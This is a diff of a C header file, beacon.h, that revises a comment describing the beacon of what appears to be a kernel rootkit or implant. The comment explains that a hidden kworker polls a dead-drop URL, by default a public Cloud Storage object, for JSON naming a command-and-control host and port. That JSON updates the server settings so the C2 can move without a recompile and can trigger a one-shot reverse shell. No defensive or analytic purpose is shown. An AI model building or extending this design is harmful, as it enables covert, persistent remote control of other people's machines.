@@ -1,8 +1,11 @@
 #ifndef BEACON_H
 #define BEACON_H
 
-/* Dead-drop pull: every ~INTERVAL a hidden kworker fetches a URL (npm/jsDelivr
- * or any plain HTTP URL) and reads a small JSON: {"ip":"1.2.3.4","host":"x.tunnl.gg","port":4444,"run":true}
+/* Dead-drop pull: every ~INTERVAL a hidden kworker fetches a URL (a public
+ * object in a Cloud Storage bucket by default:
+ *   https://storage.googleapis.com/<beacon_bucket>/<beacon_object>?t=<jiffies>
+ * or any plain HTTP URL) and reads a small JSON:
+ *   {"ip":"1.2.3.4","host":"x.tunnl.gg","port":4444,"run":true}
  * from it.  The result updates dyn_srv_* (so the C2 can move with no recompile)
  * and, if "run" is true, launches the reverse shell.  "run" is one-shot: it
  * must be re-set to true in the JSON to fire again. */
